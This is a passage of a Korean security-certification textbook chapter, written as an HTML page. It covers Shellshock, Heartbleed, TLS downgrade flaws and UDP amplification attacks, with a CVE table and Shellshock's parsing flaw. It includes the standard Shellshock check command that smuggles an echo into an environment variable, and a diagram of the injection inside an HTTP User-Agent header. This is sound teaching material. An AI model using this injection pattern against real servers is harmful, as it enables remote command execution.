@@ -1,0 +1,1466 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>주요 취약점 사례 — 정보보안기사 실기편</title>
+<link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+
+<p class="book-head">실기편 · PART 4 침해사고 분석 및 대응 · K19</p>
+<h1>주요 취약점 사례</h1>
+<p class="lead">이 장은 실기 시험에 이름으로 출제되는 대표 취약점(Vulnerability) 사례를 <strong>원리 한 문장 → 탐지 근거 → 대응 설정</strong>의 순서로 정리한다. 시험은 접근 로그(Access Log) 한 줄, 패킷 덤프 몇 바이트, 점검 도구 출력 한 화면을 주고 "어떤 취약점인가, 근거는, 조치는"을 묻는다. 그래서 이 장은 원리를 짧게 줄이고 <strong>증거를 읽는 법</strong>과 <strong>답안에 쓸 설정</strong>에 분량을 쓴다.</p>
+
+<p>다루는 것은 셋이다. 첫째, GNU Bash의 환경 변수 처리 결함인 Shellshock(셸쇼크, 2~4절). 둘째, SSL/TLS(Secure Sockets Layer / Transport Layer Security)의 구현·설계 결함인 Heartbleed, POODLE(Padding Oracle On Downgraded Legacy Encryption), BEAST(Browser Exploit Against SSL/TLS), CRIME(Compression Ratio Info-leak Made Easy), FREAK(Factoring RSA Export Keys), Logjam, DROWN(Decrypting RSA with Obsolete and Weakened eNcryption)과 그 주변 사례(5~9절). 셋째, 정상 UDP(User Datagram Protocol) 서비스를 반사 서버(Reflector)로 쓰는 증폭 공격(Amplification Attack)으로, NTP(Network Time Protocol)를 쓰는 NTP 증폭 공격(NTP Amplification Attack)과 SSDP(Simple Service Discovery Protocol) 증폭 공격, 그리고 같은 계열의 Memcached 증폭이다(10~12절). 약어의 뜻은 여기서 한 번 풀어 두고, 원리는 각 절 첫머리에서 다시 한 문장으로 정의한다.</p>
+
+<p>원리는 <a href="../../pilgi/vol2-concepts/s16-system-attacks-concept.html">필기 SECTION 16</a>(시스템 공격), <a href="../../pilgi/vol2-concepts/s21-vpn-wireless-concept.html#s8">필기 SECTION 21의 8절</a>(TLS 취약점 표), <a href="../../pilgi/vol2-concepts/s19-network-attacks-concept.html#s7">필기 SECTION 19의 7절</a>(반사·증폭 공격)에 있다. TLS 점검 명령의 기본은 <a href="k08-vpn-tls-wireless.html#s8">CHAPTER 08의 8~9절</a>, DRDoS(Distributed Reflection Denial of Service) 일반과 증폭 배수 계산은 <a href="k07-network-attack-analysis.html#s10">CHAPTER 07의 10절</a>, Snort 규칙 문법은 <a href="k16-security-devices.html">CHAPTER 16</a>을 본다. 공격을 재현하는 코드나 공격 문자열을 만드는 방법은 다루지 않는다. 로그에 찍힌 형태를 알아보는 데 필요한 만큼만 보인다. 주소는 문서용 예시 대역(192.0.2.0/24, 198.51.100.0/24, 203.0.113.0/24)과 사설 대역을 쓴다.</p>
+
+<nav class="toc">
+<strong>이 장의 순서</strong>
+<ol>
+<li><a href="#s1">취약점 사례를 읽는 틀</a></li>
+<li><a href="#s2">Shellshock의 원리: 환경 변수가 함수가 되는 순간</a></li>
+<li><a href="#s3">Shellshock의 공격 경로와 로그 탐지</a></li>
+<li><a href="#s4">Shellshock 점검과 대응</a></li>
+<li><a href="#s5">Heartbleed의 원리: 길이를 믿은 복사</a></li>
+<li><a href="#s6">Heartbleed 탐지와 대응</a></li>
+<li><a href="#s7">다운그레이드와 CBC 패딩: POODLE·BEAST·Lucky 13</a></li>
+<li><a href="#s8">압축·수출용 암호·교차 프로토콜: CRIME·FREAK·Logjam·DROWN·Sweet32</a></li>
+<li><a href="#s9">TLS 취약점 일괄 점검과 조치</a></li>
+<li><a href="#s10">NTP 증폭 DDoS: monlist</a></li>
+<li><a href="#s11">SSDP 증폭과 Memcached 증폭</a></li>
+<li><a href="#s12">증폭 DDoS 공통 대응</a></li>
+<li><a href="#s13">한눈에 정리</a></li>
+</ol>
+</nav>
+
+<!-- ====================================================== 1 -->
+<h2 id="s1">1. 취약점 사례를 읽는 틀</h2>
+
+<p><strong>정의.</strong> 취약점은 공격자가 시스템의 보안 정책(Security Policy)을 어기는 데 쓸 수 있는 설계·구현·설정상의 약점이다. 공개된 취약점에는 CVE(Common Vulnerabilities and Exposures) 식별자가 붙는다. 형식은 <code>CVE-연도-일련번호</code>이고, 심각도(Severity)는 흔히 CVSS(Common Vulnerability Scoring System) 점수(0.0~10.0)로 나타낸다. 이 장의 사례는 약점이 <strong>어디에</strong> 있었는지로 세 갈래가 된다. 프로그램이 입력을 잘못 처리한 <strong>구현 결함</strong>(Shellshock, Heartbleed), 프로토콜 규격 자체의 <strong>설계 결함</strong>(POODLE, BEAST, CRIME, Logjam), 정상 기능이 인터넷에 열려 있어 악용되는 <strong>설정·노출 문제</strong>(NTP·SSDP·Memcached 증폭)다. 갈래에 따라 대응의 중심이 다르다. 구현 결함은 패치, 설계 결함은 해당 버전·기능을 끄는 것, 노출 문제는 서비스를 닫거나 제한하는 것이다.</p>
+
+<div class="motive"><strong>왜 사례를 따로 공부하나</strong>
+개별 취약점은 해마다 수만 건이 공개되지만, 몇몇 사례는 영향 범위가 넓고 원리가 교과서적이어서 보안 교육과 시험의 표준 예제가 되었다. Shellshock은 "데이터가 코드로 해석되는" 주입 공격의 전형이고, Heartbleed는 "길이 필드를 믿은" 경계 검사 누락의 전형이며, POODLE·Logjam은 "호환성을 위해 남겨 둔 옛 방식이 새 방식의 안전성까지 깎는" 다운그레이드의 전형이다. 증폭형 DDoS(Distributed Denial of Service)는 "인증 없이 큰 응답을 주는 UDP 서비스"라는 구조적 약점의 전형이다. 이름을 외우는 것보다 이 네 가지 전형을 잡아 두면 처음 보는 사례도 같은 틀로 답할 수 있다. 남는 문제는 사례마다 대응의 <strong>순서</strong>가 중요하다는 점이다. Heartbleed는 패치 전에 키를 바꾸면 새 키가 다시 샌다. 이 순서는 각 절에서 따로 짚는다.
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="k19f1t" xmlns="http://www.w3.org/2000/svg"><title id="k19f1t">이 장의 사례 지도</title>
+<rect x="20" y="20" width="220" height="40" rx="6" class="bx-cipher"/><text x="130" y="45" class="t-c t-b">구현 결함</text>
+<rect x="250" y="20" width="220" height="40" rx="6" class="bx-cipher"/><text x="360" y="45" class="t-c t-b">프로토콜 설계 결함</text>
+<rect x="480" y="20" width="220" height="40" rx="6" class="bx-cipher"/><text x="590" y="45" class="t-c t-b">설정·노출 문제</text>
+<rect x="20" y="72" width="220" height="64" rx="6" class="bx-plain"/><text x="130" y="98" class="t-c t-b">Shellshock</text><text x="130" y="122" class="t-c t-s">Bash 환경 변수 파싱</text>
+<rect x="20" y="146" width="220" height="64" rx="6" class="bx-plain"/><text x="130" y="172" class="t-c t-b">Heartbleed</text><text x="130" y="196" class="t-c t-s">OpenSSL 하트비트 길이</text>
+<rect x="250" y="72" width="220" height="64" rx="6" class="bx-plain"/><text x="360" y="98" class="t-c t-b">POODLE · BEAST · Lucky 13</text><text x="360" y="122" class="t-c t-s">CBC 패딩·IV, 다운그레이드</text>
+<rect x="250" y="146" width="220" height="64" rx="6" class="bx-plain"/><text x="360" y="172" class="t-c t-b">CRIME · Logjam · DROWN</text><text x="360" y="196" class="t-c t-s">압축, 약한 DH, SSLv2 오라클</text>
+<rect x="480" y="72" width="220" height="64" rx="6" class="bx-plain"/><text x="590" y="98" class="t-c t-b">NTP 증폭</text><text x="590" y="122" class="t-c t-s">monlist(UDP 123)</text>
+<rect x="480" y="146" width="220" height="64" rx="6" class="bx-plain"/><text x="590" y="172" class="t-c t-b">SSDP · Memcached 증폭</text><text x="590" y="196" class="t-c t-s">UDP 1900 · UDP 11211</text>
+<rect x="20" y="224" width="220" height="56" rx="6" class="bx-proc"/><text x="130" y="248" class="t-c">대응 중심: 패치</text><text x="130" y="268" class="t-c t-s">+ 재시작, 침해 여부 확인</text>
+<rect x="250" y="224" width="220" height="56" rx="6" class="bx-proc"/><text x="360" y="248" class="t-c">대응 중심: 버전·기능 끄기</text><text x="360" y="268" class="t-c t-s">SSLv2·v3, TLS 1.0·1.1, 압축</text>
+<rect x="480" y="224" width="220" height="56" rx="6" class="bx-proc"/><text x="590" y="248" class="t-c">대응 중심: 닫기·제한</text><text x="590" y="268" class="t-c t-s">+ 출발지 위조 차단</text>
+</svg>
+<figcaption><b>그림 K19-1</b> 이 장의 사례 지도. FREAK는 수출용 RSA를 받아들인 클라이언트 구현 결함이라 경계에 걸친다(8절).</figcaption>
+</figure>
+
+<figure class="fig">
+<svg viewBox="0 0 720 214" role="img" aria-labelledby="k19f2t" xmlns="http://www.w3.org/2000/svg"><title id="k19f2t">주요 사례의 공개 연도</title>
+<path d="M30 100 L700 100" class="ln"/>
+<text x="60" y="128" class="t-c t-b">2011</text><text x="150" y="128" class="t-c t-b">2012</text><text x="240" y="128" class="t-c t-b">2013</text><text x="360" y="128" class="t-c t-b">2014</text><text x="480" y="128" class="t-c t-b">2015</text><text x="570" y="128" class="t-c t-b">2016</text><text x="660" y="128" class="t-c t-b">2018</text>
+<path d="M60 94 L60 106 M150 94 L150 106 M240 94 L240 106 M360 94 L360 106 M480 94 L480 106 M570 94 L570 106 M660 94 L660 106" class="ln"/>
+<rect x="25" y="50" width="70" height="30" rx="5" class="bx-note"/><text x="60" y="70" class="t-c">BEAST</text>
+<rect x="115" y="50" width="70" height="30" rx="5" class="bx-note"/><text x="150" y="70" class="t-c">CRIME</text>
+<rect x="195" y="16" width="90" height="30" rx="5" class="bx-note"/><text x="240" y="36" class="t-c">Lucky 13</text>
+<rect x="195" y="54" width="90" height="30" rx="5" class="bx-note"/><text x="240" y="74" class="t-c">BREACH</text>
+<rect x="300" y="16" width="120" height="30" rx="5" class="bx-cipher"/><text x="360" y="36" class="t-c">Heartbleed</text>
+<rect x="300" y="54" width="120" height="30" rx="5" class="bx-cipher"/><text x="360" y="74" class="t-c">Shellshock</text>
+<rect x="300" y="140" width="120" height="30" rx="5" class="bx-note"/><text x="360" y="160" class="t-c">POODLE</text>
+<rect x="225" y="140" width="70" height="30" rx="5" class="bx-proc"/><text x="260" y="160" class="t-c t-s">NTP 증폭</text>
+<rect x="440" y="16" width="80" height="30" rx="5" class="bx-note"/><rect x="443" y="19" width="74" height="24" rx="4" class="ln-bad"/><text x="480" y="36" class="t-c">FREAK</text>
+<rect x="440" y="54" width="80" height="30" rx="5" class="bx-note"/><text x="480" y="74" class="t-c">Logjam</text>
+<rect x="530" y="16" width="80" height="30" rx="5" class="bx-note"/><text x="570" y="36" class="t-c">DROWN</text>
+<rect x="530" y="54" width="80" height="30" rx="5" class="bx-note"/><text x="570" y="74" class="t-c">Sweet32</text>
+<rect x="615" y="54" width="90" height="30" rx="5" class="bx-proc"/><text x="660" y="74" class="t-c t-s">Memcached</text>
+<text x="360" y="188" class="t-c t-s">붉은 상자: 구현 결함 / 보라: 프로토콜 설계 / 초록: 서비스 노출(증폭)</text><text x="360" y="204" class="t-c t-s">보라에 붉은 테두리: 설계(수출용 스위트)와 구현 결함이 겹침. 연도는 대중에 공개된 해</text>
+</svg>
+<figcaption><b>그림 K19-2</b> 주요 사례의 공개 연도. 2014년에 Heartbleed(4월), Shellshock(9월), POODLE(10월)이 잇달아 나왔다. NTP monlist 증폭은 2013년 말부터 대규모로 쓰였고 2014년 초에 경보가 나왔다. 1절 표에 없는 두 사례(2013년·2016년 위의 둘째 상자)는 8절에서 다룬다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>사례</th><th>대표 CVE</th><th>대상</th><th>약점 한 줄</th><th>결과</th></tr></thead>
+<tbody>
+<tr><td>Shellshock</td><td>CVE-2014-6271 (후속 CVE-2014-7169 등)</td><td>GNU Bash 4.3 이하 전 판</td><td>환경 변수의 함수 정의 뒤에 붙은 명령까지 실행</td><td>원격 명령 실행</td></tr>
+<tr><td>Heartbleed</td><td>CVE-2014-0160</td><td>OpenSSL 1.0.1~1.0.1f</td><td>하트비트 길이 필드를 실제 길이와 비교하지 않음</td><td>프로세스 메모리 유출(최대 64KB씩)</td></tr>
+<tr><td>POODLE</td><td>CVE-2014-3566</td><td>SSL 3.0 CBC(Cipher Block Chaining)</td><td>패딩 내용을 검사하지 않는 규격 + 버전 하향</td><td>쿠키 등 평문 1바이트씩 복원</td></tr>
+<tr><td>BEAST</td><td>CVE-2011-3389</td><td>SSL 3.0·TLS 1.0 CBC</td><td>다음 레코드의 IV를 미리 알 수 있음</td><td>선택 평문으로 쿠키 추측</td></tr>
+<tr><td>CRIME</td><td>CVE-2012-4929</td><td>TLS 압축</td><td>압축 후 길이가 평문에 따라 달라짐</td><td>쿠키 추측</td></tr>
+<tr><td>FREAK</td><td>CVE-2015-0204 (OpenSSL)</td><td>수출용 RSA 수용 클라이언트</td><td>요청하지 않은 512비트 RSA 키를 받아들임</td><td>세션 해독·위조</td></tr>
+<tr><td>Logjam</td><td>CVE-2015-4000</td><td>DHE_EXPORT, 약한 DH 그룹</td><td>512비트 DH로 하향</td><td>세션 해독·위조</td></tr>
+<tr><td>DROWN</td><td>CVE-2016-0800</td><td>SSLv2를 켠 서버(같은 키를 쓰는 다른 서버 포함)</td><td>SSLv2를 RSA 복호 오라클로 사용</td><td>RSA 키 전송(Key Transport) 방식 TLS 세션 해독</td></tr>
+<tr><td>NTP 증폭</td><td>CVE-2013-5211</td><td>monlist를 허용하는 ntpd</td><td>위조 출발지 요청에 긴 목록 응답</td><td>DRDoS</td></tr>
+<tr><td>SSDP 증폭</td><td>—(기기별 설정 문제)</td><td>WAN에 UPnP(Universal Plug and Play) 검색을 연 기기</td><td>위조 출발지 M-SEARCH에 여러 응답</td><td>DRDoS</td></tr>
+</tbody>
+</table>
+</div>
+
+<p>수정판 기준은 답안의 "근본 조치"에 그대로 쓰인다. Heartbleed는 OpenSSL 1.0.1g, NTP monlist는 ntpd 4.2.7p26에서 고쳐졌다. FREAK(OpenSSL 클라이언트)는 OpenSSL 0.9.8zd·1.0.0p·1.0.1k에서, DROWN은 OpenSSL 1.0.1s·1.0.2g에서 SSLv2를 기본으로 끄면서 막혔다. Shellshock은 4.3 이하 모든 판이 해당되어 상류 판 번호보다 배포판 보안 업데이트(변경 기록의 CVE 번호)로 판정한다(4절).</p>
+
+<div class="tip"><strong>답안 쓰는 법 — 사례형 4단</strong>
+<ul>
+<li>① <strong>이름</strong>: 정확한 명칭 하나(필요하면 CVE). ② <strong>원리</strong>: 한 문장, "무엇이 무엇을 검사하지 않아서 무엇이 된다". ③ <strong>근거</strong>: 지문에서 인용할 수 있는 값 두 개 이상(헤더 문자열, 레코드 타입·길이, 출발지 포트, 응답 크기). ④ <strong>대응</strong>: 즉시 조치(차단 규칙·기능 끄기)와 근본 조치(패치·설정), 사후 조치(키 교체·침해 여부 확인)를 나눠 쓴다.</li>
+<li>"최신 패치 적용"만 쓰면 부분 점수다. 어떤 패키지를, 무엇을 재시작하고, 무엇을 바꾸는지까지 쓴다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>CVE 번호의 연도는 번호가 <strong>할당된</strong> 해이지 공개된 해가 아니다. NTP monlist 증폭(CVE-2013-5211)은 2014년 초에 널리 알려졌다.</li>
+<li>Heartbleed는 TLS 규격의 결함이 아니라 OpenSSL 구현의 결함이다. 반대로 POODLE은 SSL 3.0 규격 자체의 결함이라 어느 구현이든 SSL 3.0을 쓰면 해당된다.</li>
+<li>증폭 공격의 반사 서버는 "취약한 서버"이자 "피해 경로"일 뿐 공격 출발지가 아니다. 반사 서버 운영자의 조치와 피해자의 조치는 다르다(12절).</li>
+</ul>
+</div>
+
+<!-- ====================================================== 2 -->
+<h2 id="s2">2. Shellshock의 원리: 환경 변수가 함수가 되는 순간</h2>
+
+<p><strong>정의.</strong> Shellshock(CVE-2014-6271)은 GNU Bash가 시작할 때 환경 변수(Environment Variable) 값이 <code>() {</code>로 시작하면 그것을 셸 함수 정의로 읽어 들이면서, 함수 본문이 끝난 뒤에 붙은 명령까지 그 자리에서 실행해 버리던 구현 결함이다. Bash Bug라고도 부른다. 공격자가 환경 변수의 값을 정할 수 있고 그 환경으로 bash가 실행되는 곳이면 어디서든 원격 명령 실행이 된다. 메모리를 넘치게 하는 공격이 아니라, 데이터가 코드로 해석되는 <strong>코드 주입</strong>이다. 시스템 공격 일반은 <a href="../../pilgi/vol2-concepts/s16-system-attacks-concept.html">필기 SECTION 16</a>을 본다.</p>
+
+<div class="motive"><strong>왜 이런 기능이 있었나 — 그리고 무엇이 문제였나</strong>
+bash에는 셸 함수를 자식 bash에게 물려주는 기능(<code>export -f</code>)이 있다. 부모와 자식 프로세스 사이에 문자열을 넘기는 통로는 환경 변수뿐이므로, bash는 함수를 "이름=() { 본문 }" 꼴의 환경 변수로 내보내고, 자식 bash는 시작할 때 모든 환경 변수를 훑어 이 꼴인 것을 다시 함수로 정의했다. 문제는 두 가지였다. 첫째, 자식 bash는 함수 정의를 만들려고 그 값을 <strong>셸 파서에 통째로 넣었고</strong>, 파서는 함수 정의가 끝난 뒤의 문자열도 이어서 실행했다. 둘째, 어떤 환경 변수든(이름이 무엇이든) 값만 <code>() {</code>로 시작하면 이 처리를 탔다. 그런데 웹 서버의 CGI(Common Gateway Interface), DHCP(Dynamic Host Configuration Protocol) 클라이언트 스크립트처럼 <strong>원격 사용자가 보낸 값을 환경 변수에 담아 셸을 실행하는</strong> 프로그램이 많았다. 기능 하나가 수십 년 동안 인터넷에서 닿을 수 있는 코드 실행 통로였던 셈이다. 첫 패치 뒤에도 파서 버그가 연달아 발견되었고, 최종 해결은 "특별한 이름의 변수만 함수로 읽는다"로 공격 표면(Attack Surface) 자체를 줄이는 것이었다(심화 상자).
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 220" role="img" aria-labelledby="k19f3t" xmlns="http://www.w3.org/2000/svg"><title id="k19f3t">정상적인 함수 내보내기</title><defs><marker id="k19f3a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="30" width="190" height="110" rx="6" class="bx-plain"/>
+<text x="115" y="54" class="t-c t-b">부모 bash</text>
+<text x="34" y="82" class="t-m t-sk">hello() { echo hi; }</text>
+<text x="34" y="106" class="t-m t-sk">export -f hello</text>
+<text x="34" y="128" class="t-m t-sk">bash -c 'hello'</text>
+<rect x="260" y="50" width="200" height="70" rx="6" class="bx-note"/>
+<text x="360" y="74" class="t-c t-b">환경 변수</text>
+<text x="360" y="100" class="t-c t-m t-sk">hello=() { echo hi; }</text>
+<rect x="510" y="30" width="190" height="110" rx="6" class="bx-proc"/>
+<text x="605" y="54" class="t-c t-b">자식 bash</text>
+<text x="605" y="82" class="t-c t-sk">① 시작 시 환경 훑기</text>
+<text x="605" y="106" class="t-c t-sk">② "() {"이면 함수 정의</text>
+<text x="605" y="128" class="t-c t-sk">③ hello 실행 → hi</text>
+<path d="M210 85 L258 85" class="ln" marker-end="url(#k19f3a)"/>
+<path d="M460 85 L508 85" class="ln" marker-end="url(#k19f3a)"/>
+<text x="360" y="170" class="t-c t-s">함수를 물려주는 통로가 환경 변수뿐이라, 자식은 값의 모양("() {")만 보고 함수로 읽었다</text>
+<text x="360" y="196" class="t-c t-s">(패치 전의 형식. 패치 뒤에는 변수 이름이 BASH_FUNC_hello%% 꼴로 바뀌었다)</text>
+</svg>
+<figcaption><b>그림 K19-3</b> 정상적인 함수 내보내기. 패치 전 bash는 함수를 함수 이름 그대로의 환경 변수로 내보냈다.</figcaption>
+</figure>
+
+<figure class="fig">
+<svg viewBox="0 0 720 290" role="img" aria-labelledby="k19f4t" xmlns="http://www.w3.org/2000/svg"><title id="k19f4t">취약한 bash가 환경 변수를 파싱하는 과정</title><defs><marker id="k19f4a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f4b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="360" y="22" class="t-c t-b">환경 변수 X의 값</text>
+<rect x="110" y="34" width="150" height="40" rx="4" class="bx-plain"/><text x="185" y="59" class="t-c t-m">() { :;};</text>
+<rect x="260" y="34" width="350" height="40" rx="4" class="bx-cipher"/><text x="435" y="59" class="t-c t-m">echo vulnerable</text>
+<text x="185" y="96" class="t-c t-s">함수 정의 부분</text>
+<text x="435" y="96" class="t-c t-sb">함수 정의 뒤에 붙은 명령</text>
+<path d="M185 104 L185 140" class="ln" marker-end="url(#k19f4a)"/>
+<path d="M435 104 L435 140" class="ln-bad" marker-end="url(#k19f4b)"/>
+<rect x="60" y="142" width="250" height="56" rx="6" class="bx-proc"/><text x="185" y="166" class="t-c">함수 X 정의(본문은 빈 명령 :)</text><text x="185" y="188" class="t-c t-s">여기까지가 의도한 동작</text>
+<rect x="330" y="142" width="330" height="56" rx="6" class="bx-cipher"/><text x="495" y="166" class="t-c t-b">파서가 이어서 그대로 실행</text><text x="495" y="188" class="t-c t-s">스크립트가 시작되기도 전에, 그 프로세스 권한으로</text>
+<rect x="60" y="222" width="600" height="46" rx="6" class="bx-note"/>
+<text x="360" y="242" class="t-c t-sk">취약 bash: 변수 이름과 상관없이 값이 "() {"로 시작하면 이 처리를 탔다</text>
+<text x="360" y="260" class="t-c t-sk">→ HTTP_USER_AGENT처럼 원격 사용자가 값을 정하는 변수도 해당</text>
+</svg>
+<figcaption><b>그림 K19-4</b> 취약한 bash의 파싱. <code>:</code>은 아무것도 하지 않는 내장 명령이고 <code>{ :;}</code>는 빈 함수 본문이다. 실제 공격에서는 오른쪽 붉은 부분에 다운로드·셸 연결 명령이 들어간다.</figcaption>
+</figure>
+
+<p>취약 여부 점검에 배포판 보안 공지가 함께 제시한 시험 명령이 있다. 해가 없는 <code>echo</code>만 쓰므로 운영 서버에서도 쓸 수 있다.</p>
+
+<pre><code>$ env x='() { :;}; echo vulnerable' bash -c "echo this is a test"
+vulnerable
+this is a test</code></pre>
+<ul>
+<li><code>env x='…'</code>: 환경 변수 x를 그 값으로 둔 채 뒤의 명령을 실행한다.</li>
+<li><code>bash -c "echo this is a test"</code>: 새 bash를 띄워 무해한 명령 하나를 시킨다. 새 bash는 시작하면서 환경 변수 x를 훑는다.</li>
+<li>출력 첫 줄 <code>vulnerable</code>: 함수 정의 뒤에 붙은 <code>echo vulnerable</code>이 실행되었다. <strong>취약</strong>이다. 스크립트가 시키지 않은 명령이 스크립트보다 먼저 실행되었다는 점이 핵심이다.</li>
+</ul>
+
+<pre><code>$ env x='() { :;}; echo vulnerable' bash -c "echo this is a test"
+this is a test</code></pre>
+<ul>
+<li><code>vulnerable</code> 없이 <code>this is a test</code>만 나오면 <strong>양호</strong>다. 첫 단계 패치만 적용된 bash는 이 앞에 <code>bash: warning: x: ignoring function definition attempt</code>, <code>bash: error importing function definition for `x'</code> 같은 경고를 함께 찍는다. 경고가 나와도 <code>vulnerable</code>이 없으면 이 시험은 통과지만, 후속 CVE까지 고친 판인지는 4절의 패키지 확인으로 따로 본다.</li>
+</ul>
+
+<p>패치된 bash에서 함수를 내보내면 환경 변수의 이름이 바뀐 것을 볼 수 있다.</p>
+
+<pre><code>$ hello() { echo "hi from function"; }
+$ export -f hello
+$ env | grep -A1 hello
+BASH_FUNC_hello%%=() {  echo "hi from function"
+}</code></pre>
+<ul>
+<li>변수 이름이 <code>hello</code>가 아니라 <code>BASH_FUNC_hello%%</code>다. 패치된 bash는 이렇게 <strong>접두사·접미사가 붙은 이름</strong>의 변수만 함수로 읽는다. <code>HTTP_USER_AGENT</code>처럼 이름이 다른 변수는 값이 무엇이든 파서에 들어가지 않는다.</li>
+<li>접미사는 배포판에 따라 <code>%%</code> 대신 <code>()</code>인 것도 있다(<code>BASH_FUNC_hello()</code>). 원리는 같다.</li>
+</ul>
+
+<div class="deep"><strong>심화 — 왜 패치가 여러 번 나왔나: 증상 수정과 공격 표면 축소</strong>
+<p>취약한 bash는 값의 처음 네 글자가 정확히 <code>() {</code>인지만 보고 그 값을 함수 정의 파서에 넣었다. 첫 패치(CVE-2014-6271 수정)는 "함수 정의 하나만 파싱하고 뒤에 명령이 있으면 거부"하도록 고쳤다. 그러나 공격자가 고른 문자열이 여전히 셸 파서까지 들어갔기 때문에, 파서 자체의 다른 버그를 건드리는 입력이 곧바로 발견되었다(CVE-2014-7169과 그 뒤의 여러 건). 이것은 "나쁜 입력을 골라 막는" 방식의 한계다. 파서처럼 복잡한 코드는 모든 나쁜 입력을 열거할 수 없다.</p>
+<p>최종 수정은 방향을 바꿨다. 함수를 담는 변수에 <code>BASH_FUNC_</code> 접두사와 <code>%%</code>(또는 <code>()</code>) 접미사를 붙이고, 이 이름의 변수만 함수로 읽는다. CGI나 DHCP 클라이언트는 이런 이름의 변수를 만들지 않으므로, 원격 입력이 파서에 닿는 길 자체가 사라졌다. 입력 검증(Input Validation)보다 <strong>신뢰 경계에서 해석기에 닿는 경로를 없애는 것</strong>이 근본 대책이라는 교훈이다. 같은 교훈이 SQL 삽입에서 문자열 필터보다 매개변수화 질의가 근본 대책인 이유이기도 하다.</p>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>Shellshock은 버퍼 오버플로(Buffer Overflow)가 아니다. 메모리 경계 문제 없이 문자열이 명령으로 해석되는 코드 주입이다.</li>
+<li>영향을 받는 것은 <strong>bash</strong>다. 데비안·우분투의 <code>/bin/sh</code>는 dash라서 <code>system()</code>이 <code>/bin/sh -c</code>로 셸을 띄우는 경로는 해당되지 않는다. 레드햇 계열은 <code>/bin/sh</code>가 bash를 가리키므로 같은 경로가 해당된다. 단, 어느 배포판이든 스크립트 첫 줄이 <code>#!/bin/bash</code>이면 해당된다.</li>
+<li>명령은 bash가 <strong>시작할 때</strong> 실행된다. 스크립트 내용과 상관없다. 빈 스크립트여도 bash로 실행되기만 하면 된다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 3 -->
+<h2 id="s3">3. Shellshock의 공격 경로와 로그 탐지</h2>
+
+<p><strong>정의.</strong> Shellshock이 원격 공격이 되려면 두 조건이 함께 있어야 한다. ① 원격 사용자가 <strong>값을 정할 수 있는 환경 변수</strong>가 있고, ② 그 환경을 물려받은 채 <strong>bash가 실행</strong>되어야 한다. 대표 경로는 웹 서버의 CGI, DHCP 클라이언트, SSH(Secure Shell)의 강제 명령이다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="k19f5t" xmlns="http://www.w3.org/2000/svg"><title id="k19f5t">CGI를 통한 Shellshock 공격 경로</title><defs><marker id="k19f5a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f5b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="30" width="150" height="110" rx="6" class="bx-cipher"/>
+<text x="95" y="54" class="t-c t-b">공격자</text>
+<text x="95" y="80" class="t-c t-s">GET /cgi-bin/a.cgi</text>
+<text x="95" y="100" class="t-c t-s">User-Agent:</text>
+<text x="95" y="120" class="t-c t-sb">() { :;}; 명령</text>
+<rect x="210" y="30" width="150" height="110" rx="6" class="bx-plain"/>
+<text x="285" y="54" class="t-c t-b">웹 서버</text>
+<text x="285" y="80" class="t-c t-s">mod_cgi가 요청 헤더를</text>
+<text x="285" y="100" class="t-c t-s">환경 변수로 옮김</text>
+<text x="285" y="120" class="t-c t-s">HTTP_USER_AGENT=…</text>
+<rect x="400" y="30" width="140" height="110" rx="6" class="bx-plain"/>
+<text x="470" y="54" class="t-c t-b">CGI 실행</text>
+<text x="470" y="80" class="t-c t-s">#!/bin/bash 스크립트</text>
+<text x="470" y="100" class="t-c t-s">또는 스크립트 안의</text>
+<text x="470" y="120" class="t-c t-s">bash 호출</text>
+<rect x="580" y="30" width="120" height="110" rx="6" class="bx-cipher"/>
+<text x="640" y="54" class="t-c t-b">bash 시작</text>
+<text x="640" y="80" class="t-c t-s">환경 변수 파싱</text>
+<text x="640" y="100" class="t-c t-sb">명령 실행</text>
+<text x="640" y="120" class="t-c t-s">(웹 서버 계정)</text>
+<path d="M170 85 L208 85" class="ln-bad" marker-end="url(#k19f5b)"/>
+<path d="M360 85 L398 85" class="ln" marker-end="url(#k19f5a)"/>
+<path d="M540 85 L578 85" class="ln" marker-end="url(#k19f5a)"/>
+<rect x="20" y="170" width="330" height="110" rx="6" class="bx-note"/>
+<text x="185" y="194" class="t-c t-b">CGI가 만드는 환경 변수(일부)</text>
+<text x="36" y="220" class="t-m t-sk">HTTP_USER_AGENT  HTTP_REFERER</text>
+<text x="36" y="242" class="t-m t-sk">HTTP_COOKIE      HTTP_임의헤더</text>
+<text x="36" y="264" class="t-m t-sk">QUERY_STRING     REMOTE_ADDR</text>
+<rect x="370" y="170" width="330" height="110" rx="6" class="bx-proc"/>
+<text x="535" y="194" class="t-c t-b">끊을 수 있는 고리</text>
+<text x="535" y="220" class="t-c t-sk">헤더 검사(IPS·WAF) → 첫 화살표</text>
+<text x="535" y="242" class="t-c t-sk">불필요한 CGI 제거 → 둘째 화살표</text>
+<text x="535" y="264" class="t-c t-sk">bash 패치 → 셋째 화살표(근본)</text>
+</svg>
